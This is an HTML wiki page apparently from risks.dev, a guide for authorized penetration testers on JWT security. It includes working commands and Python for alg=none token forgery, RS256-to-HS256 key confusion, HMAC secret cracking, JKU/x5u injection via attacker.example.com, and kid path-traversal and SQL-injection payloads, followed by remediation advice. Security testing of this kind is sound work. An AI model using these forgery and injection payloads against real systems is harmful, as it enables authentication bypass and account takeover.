@@ -1,0 +1,392 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing JWT Token Security | risks.dev</title>
+<meta name="description" content="Assessing JSON Web Token implementations for cryptographic weaknesses, algorithm confusion attacks, and authorization bypass vulnerabilities during...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-jwt-token-security">
+<meta property="og:title" content="Testing JWT Token Security | risks.dev">
+<meta property="og:description" content="Assessing JSON Web Token implementations for cryptographic weaknesses, algorithm confusion attacks, and authorization bypass vulnerabilities during...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-jwt-token-security">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Testing JWT Token Security</h1>
+<p class="lead">Assessing JSON Web Token implementations for cryptographic weaknesses, algorithm confusion attacks, and authorization bypass vulnerabilities during security engagements.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 18, 2026: corrected the jwt_tool install.</p>
+</blockquote>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During authorized penetration tests when the application uses JWT for authentication or authorization</li>
+<li>When assessing API security where JWTs are passed as Bearer tokens or in cookies</li>
+<li>For evaluating SSO implementations that use JWT/JWS/JWE tokens</li>
+<li>When testing OAuth 2.0 or OpenID Connect flows that issue JWTs</li>
+<li>During security audits of microservice architectures using JWT for inter-service authentication</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li><strong>Authorization</strong>: Written penetration testing agreement for the target</li>
+<li><strong>jwt_tool</strong>: JWT attack toolkit (<code>git clone https://github.com/ticarpi/jwt_tool.git</code>, then <code>pip install -r jwt_tool/requirements.txt</code>)</li>
+<li><strong>Burp Suite Professional</strong>: With JSON Web Token extension from BApp Store</li>
+<li><strong>Python PyJWT</strong>: For scripting custom JWT attacks (<code>pip install pyjwt</code>)</li>
+<li><strong>Hashcat</strong>: For brute-forcing HMAC secrets (<code>apt install hashcat</code>)</li>
+<li><strong>jq</strong>: For JSON processing</li>
+<li><strong>Target JWT</strong>: A valid JWT token from the application</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-decode-and-analyze-the-jwt-structure">Step 1: Decode and Analyze the JWT Structure</h3>
+<p>Extract and examine the header, payload, and signature components.</p>
+<pre tabindex="0"><code># Decode JWT parts (base64url decode)
+JWT=&quot;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwiaWF0IjoxNTE2MjM5MDIyfQ.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c&quot;
+
+# Decode header
+echo &quot;$JWT&quot; | cut -d. -f1 | base64 -d 2&gt;/dev/null | jq .
+# Output: {&quot;alg&quot;:&quot;HS256&quot;,&quot;typ&quot;:&quot;JWT&quot;}
+
+# Decode payload
+echo &quot;$JWT&quot; | cut -d. -f2 | base64 -d 2&gt;/dev/null | jq .
+# Output: {&quot;sub&quot;:&quot;1234567890&quot;,&quot;name&quot;:&quot;John Doe&quot;,&quot;iat&quot;:1516239022}
+
+# Using jwt_tool for comprehensive analysis
+python3 jwt_tool.py &quot;$JWT&quot;
+
+# Check for sensitive data in the payload:
+# - PII (email, phone, address)
+# - Internal IDs or database references
+# - Role/permission claims
+# - Expiration times (exp, nbf, iat)
+# - Issuer (iss) and audience (aud)</code></pre>
+<h3 id="s-step-2-test-algorithm-none-attack">Step 2: Test Algorithm None Attack</h3>
+<p>Attempt to forge tokens by setting the algorithm to &quot;none&quot;.</p>
+<pre tabindex="0"><code># jwt_tool algorithm none attack
+python3 jwt_tool.py &quot;$JWT&quot; -X a
+
+# Manual none algorithm attack
+# Create header: {&quot;alg&quot;:&quot;none&quot;,&quot;typ&quot;:&quot;JWT&quot;}
+HEADER=$(echo -n '{&quot;alg&quot;:&quot;none&quot;,&quot;typ&quot;:&quot;JWT&quot;}' | base64 | tr -d '=' | tr '+/' '-_')
+
+# Create modified payload (change role to admin)
+PAYLOAD=$(echo -n '{&quot;sub&quot;:&quot;1234567890&quot;,&quot;name&quot;:&quot;John Doe&quot;,&quot;role&quot;:&quot;admin&quot;,&quot;iat&quot;:1516239022}' | base64 | tr -d '=' | tr '+/' '-_')
+
+# Construct token with empty signature
+FORGED_JWT=&quot;${HEADER}.${PAYLOAD}.&quot;
+echo &quot;Forged JWT: $FORGED_JWT&quot;
+
+# Test the forged token
+curl -s -H &quot;Authorization: Bearer $FORGED_JWT&quot; \
+  &quot;https://target.example.com/api/admin/users&quot; | jq .
+
+# Try variations: &quot;None&quot;, &quot;NONE&quot;, &quot;nOnE&quot;
+for alg in none None NONE nOnE; do
+  HEADER=$(echo -n &quot;{\&quot;alg\&quot;:\&quot;$alg\&quot;,\&quot;typ\&quot;:\&quot;JWT\&quot;}&quot; | base64 | tr -d '=' | tr '+/' '-_')
+  FORGED=&quot;${HEADER}.${PAYLOAD}.&quot;
+  echo -n &quot;alg=$alg: &quot;
+  curl -s -o /dev/null -w &quot;%{http_code}&quot; \
+    -H &quot;Authorization: Bearer $FORGED&quot; \
+    &quot;https://target.example.com/api/admin/users&quot;
+  echo
+done</code></pre>
+<h3 id="s-step-3-test-algorithm-confusion-rs256-to-hs256">Step 3: Test Algorithm Confusion (RS256 to HS256)</h3>
+<p>If the server uses RS256, try switching to HS256 and signing with the public key.</p>
+<pre tabindex="0"><code># Step 1: Obtain the server's public key
+# Check common locations
+curl -s &quot;https://target.example.com/.well-known/jwks.json&quot; | jq .
+curl -s &quot;https://target.example.com/.well-known/openid-configuration&quot; | jq .jwks_uri
+curl -s &quot;https://target.example.com/oauth/certs&quot; | jq .
+
+# Step 2: Extract public key from JWKS
+# Save the JWKS and convert to PEM format
+# Use jwt_tool or openssl
+
+# Step 3: jwt_tool key confusion attack
+python3 jwt_tool.py &quot;$JWT&quot; -X k -pk public_key.pem
+
+# Manual algorithm confusion attack with Python
+python3 &lt;&lt; 'PYEOF'
+import jwt
+import json
+
+# Read the server's RSA public key
+with open('public_key.pem', 'r') as f:
+    public_key = f.read()
+
+# Create forged payload
+payload = {
+    &quot;sub&quot;: &quot;1234567890&quot;,
+    &quot;name&quot;: &quot;Admin User&quot;,
+    &quot;role&quot;: &quot;admin&quot;,
+    &quot;iat&quot;: 1516239022,
+    &quot;exp&quot;: 9999999999
+}
+
+# Sign with HS256 using the RSA public key as the HMAC secret
+forged_token = jwt.encode(payload, public_key, algorithm='HS256')
+print(f&quot;Forged token: {forged_token}&quot;)
+PYEOF
+
+# Test the forged token
+curl -s -H &quot;Authorization: Bearer $FORGED_TOKEN&quot; \
+  &quot;https://target.example.com/api/admin/users&quot;</code></pre>
+<h3 id="s-step-4-brute-force-hmac-secret">Step 4: Brute-Force HMAC Secret</h3>
+<p>If HS256 is used, attempt to crack the signing secret.</p>
+<pre tabindex="0"><code># Using jwt_tool with common secrets
+python3 jwt_tool.py &quot;$JWT&quot; -C -d /usr/share/wordlists/rockyou.txt
+
+# Using hashcat for GPU-accelerated cracking
+# Mode 16500 = JWT (HS256)
+hashcat -a 0 -m 16500 &quot;$JWT&quot; /usr/share/wordlists/rockyou.txt
+
+# Using john the ripper
+echo &quot;$JWT&quot; &gt; jwt_hash.txt
+john jwt_hash.txt --wordlist=/usr/share/wordlists/rockyou.txt --format=HMAC-SHA256
+
+# If secret is found, forge arbitrary tokens
+python3 &lt;&lt; 'PYEOF'
+import jwt
+
+secret = &quot;cracked_secret_here&quot;
+payload = {
+    &quot;sub&quot;: &quot;1&quot;,
+    &quot;name&quot;: &quot;Admin&quot;,
+    &quot;role&quot;: &quot;admin&quot;,
+    &quot;exp&quot;: 9999999999
+}
+token = jwt.encode(payload, secret, algorithm='HS256')
+print(f&quot;Forged token: {token}&quot;)
+PYEOF</code></pre>
+<h3 id="s-step-5-test-jwt-claim-manipulation-and-injection">Step 5: Test JWT Claim Manipulation and Injection</h3>
+<p>Modify JWT claims to escalate privileges or bypass authorization.</p>
+<pre tabindex="0"><code># Using jwt_tool for claim tampering
+# Change role claim
+python3 jwt_tool.py &quot;$JWT&quot; -T -S hs256 -p &quot;known_secret&quot; \
+  -pc role -pv admin
+
+# Test common claim attacks:
+
+# 1. JKU (JWK Set URL) injection
+python3 jwt_tool.py &quot;$JWT&quot; -X s -ju &quot;https://attacker.example.com/jwks.json&quot;
+# Host attacker-controlled JWKS at the URL
+
+# 2. KID (Key ID) injection
+# SQL injection in kid parameter
+python3 jwt_tool.py &quot;$JWT&quot; -I -hc kid -hv &quot;../../dev/null&quot; -S hs256 -p &quot;&quot;
+# If kid is used in file path lookup, point to /dev/null (empty key)
+
+# SQL injection via kid
+python3 jwt_tool.py &quot;$JWT&quot; -I -hc kid -hv &quot;' UNION SELECT 'secret' --&quot; -S hs256 -p &quot;secret&quot;
+
+# 3. x5u (X.509 URL) injection
+python3 jwt_tool.py &quot;$JWT&quot; -X s -x5u &quot;https://attacker.example.com/cert.pem&quot;
+
+# 4. Modify subject and role claims
+python3 jwt_tool.py &quot;$JWT&quot; -T -S hs256 -p &quot;secret&quot; \
+  -pc sub -pv &quot;admin@target.com&quot; \
+  -pc role -pv &quot;superadmin&quot;</code></pre>
+<h3 id="s-step-6-test-token-lifetime-and-revocation">Step 6: Test Token Lifetime and Revocation</h3>
+<p>Assess token expiration enforcement and revocation capabilities.</p>
+<pre tabindex="0"><code># Test expired token acceptance
+python3 &lt;&lt; 'PYEOF'
+import jwt
+import time
+
+secret = &quot;known_secret&quot;
+# Create token that expired 1 hour ago
+payload = {
+    &quot;sub&quot;: &quot;user123&quot;,
+    &quot;role&quot;: &quot;user&quot;,
+    &quot;exp&quot;: int(time.time()) - 3600,
+    &quot;iat&quot;: int(time.time()) - 7200
+}
+expired_token = jwt.encode(payload, secret, algorithm='HS256')
+print(f&quot;Expired token: {expired_token}&quot;)
+PYEOF
+
+curl -s -H &quot;Authorization: Bearer $EXPIRED_TOKEN&quot; \
+  &quot;https://target.example.com/api/profile&quot; -w &quot;%{http_code}&quot;
+
+# Test token with far-future expiration
+python3 &lt;&lt; 'PYEOF'
+import jwt
+
+secret = &quot;known_secret&quot;
+payload = {
+    &quot;sub&quot;: &quot;user123&quot;,
+    &quot;role&quot;: &quot;user&quot;,
+    &quot;exp&quot;: 32503680000  # Year 3000
+}
+long_lived = jwt.encode(payload, secret, algorithm='HS256')
+print(f&quot;Long-lived token: {long_lived}&quot;)
+PYEOF
+
+# Test token reuse after logout
+# 1. Capture JWT before logout
+# 2. Log out (call /auth/logout)
+# 3. Try using the captured JWT again
+curl -s -H &quot;Authorization: Bearer $PRE_LOGOUT_TOKEN&quot; \
+  &quot;https://target.example.com/api/profile&quot; -w &quot;%{http_code}&quot;
+# If 200, tokens are not revoked on logout
+
+# Test token reuse after password change
+# Similar test: capture JWT, change password, reuse old JWT</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Algorithm None Attack</strong></td>
+<td>Removing signature verification by setting <code>alg</code> to <code>none</code></td>
+</tr>
+<tr>
+<td><strong>Algorithm Confusion</strong></td>
+<td>Switching from RS256 to HS256 and signing with the public key as HMAC secret</td>
+</tr>
+<tr>
+<td><strong>HMAC Brute Force</strong></td>
+<td>Cracking weak HS256 signing secrets using wordlists or brute force</td>
+</tr>
+<tr>
+<td><strong>JKU/x5u Injection</strong></td>
+<td>Pointing JWT header URLs to attacker-controlled key servers</td>
+</tr>
+<tr>
+<td><strong>KID Injection</strong></td>
+<td>Exploiting SQL injection or path traversal in the Key ID header parameter</td>
+</tr>
+<tr>
+<td><strong>Claim Tampering</strong></td>
+<td>Modifying payload claims (role, sub, permissions) after compromising the signing key</td>
+</tr>
+<tr>
+<td><strong>Token Revocation</strong></td>
+<td>The ability (or inability) to invalidate tokens before their expiration</td>
+</tr>
+<tr>
+<td><strong>JWE vs JWS</strong></td>
+<td>JSON Web Encryption (confidentiality) vs JSON Web Signature (integrity)</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>jwt_tool</strong></td>
+<td>Comprehensive JWT testing toolkit with automated attack modules</td>
+</tr>
+<tr>
+<td><strong>Burp JWT Editor</strong></td>
+<td>Burp Suite extension for real-time JWT manipulation</td>
+</tr>
+<tr>
+<td><strong>Hashcat</strong></td>
+<td>GPU-accelerated HMAC secret brute-forcing (mode 16500)</td>
+</tr>
+<tr>
+<td><strong>John the Ripper</strong></td>
+<td>CPU-based JWT secret cracking</td>
+</tr>
+<tr>
+<td><strong>PyJWT</strong></td>
+<td>Python library for programmatic JWT creation and manipulation</td>
+</tr>
+<tr>
+<td><strong>jwt.io</strong></td>
+<td>Online JWT decoder for quick analysis (do not paste production tokens)</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-1-algorithm-none-bypass">Scenario 1: Algorithm None Bypass</h3>
+<p>The JWT library accepts <code>&quot;alg&quot;:&quot;none&quot;</code> tokens, allowing any user to forge admin tokens by simply removing the signature and changing the algorithm header.</p>
+<h3 id="s-scenario-2-weak-hmac-secret">Scenario 2: Weak HMAC Secret</h3>
+<p>The application uses HS256 with a dictionary word as the signing secret. Hashcat cracks the secret in minutes, enabling complete token forgery and admin impersonation.</p>
+<h3 id="s-scenario-3-algorithm-confusion-on-sso">Scenario 3: Algorithm Confusion on SSO</h3>
+<p>An SSO provider uses RS256 but the consumer application also accepts HS256. The attacker signs a forged token with the publicly available RSA public key using HS256.</p>
+<h3 id="s-scenario-4-kid-sql-injection">Scenario 4: KID SQL Injection</h3>
+<p>The <code>kid</code> header parameter is used in a SQL query to look up signing keys. Injecting <code>' UNION SELECT 'attacker_secret' --</code> allows the attacker to control the signing key.</p>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## JWT Security Finding
+
+**Vulnerability**: JWT Algorithm Confusion (RS256 to HS256)
+**Severity**: Critical (CVSS 9.8)
+**Location**: Authorization header across all API endpoints
+**OWASP Category**: A02:2021 - Cryptographic Failures
+
+### JWT Configuration
+| Property | Value |
+|----------|-------|
+| Algorithm | RS256 (also accepts HS256) |
+| Issuer | auth.target.example.com |
+| Expiration | 24 hours |
+| Public Key | Available at /.well-known/jwks.json |
+| Revocation | Not implemented |
+
+### Attacks Confirmed
+| Attack | Result |
+|--------|--------|
+| Algorithm None | Blocked |
+| Algorithm Confusion (RS256→HS256) | VULNERABLE |
+| HMAC Brute Force | N/A (RSA) |
+| KID Injection | Not present |
+| Expired Token Reuse | Accepted (no revocation) |
+
+### Impact
+- Complete authentication bypass via forged admin tokens
+- Any user can escalate to any role by forging JWT claims
+- Tokens remain valid after logout (no server-side revocation)
+
+### Recommendation
+1. Enforce algorithm allowlisting on the server side (reject unexpected algorithms)
+2. Use asymmetric algorithms (RS256/ES256) with proper key management
+3. Implement token revocation via a blocklist or short expiration with refresh tokens
+4. Validate all JWT claims server-side (iss, aud, exp, nbf)
+5. Use a minimum key length of 256 bits for HMAC secrets</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-jwt-token-security</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083, T1027</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-jwt-tool">jwt_tool</a>, <a href="/wiki/security-tools#t-burp-jwt-editor">Burp JWT Editor</a>, <a href="/wiki/security-tools#t-hashcat">Hashcat</a>, <a href="/wiki/security-tools#t-john-the-ripper">John the Ripper</a>, <a href="/wiki/security-tools#t-pyjwt">PyJWT</a>, <a href="/wiki/security-tools#t-jwt-io">jwt.io</a></li>
+<li><a href="/skills/testing-jwt-token-security/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/implementing-jwt-signing-and-verification">Implementing JWT Signing and Verification</a></li><li><a href="/wiki/guides/testing-oauth2-implementation-flaws">Testing OAuth2 Implementation Flaws</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/testing-api-authentication-weaknesses">Testing API Authentication Weaknesses</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-jwt-none-algorithm-attack">Performing JWT None Algorithm Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/testing-for-json-web-token-vulnerabilities">Testing for JSON Web Token Vulnerabilities</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
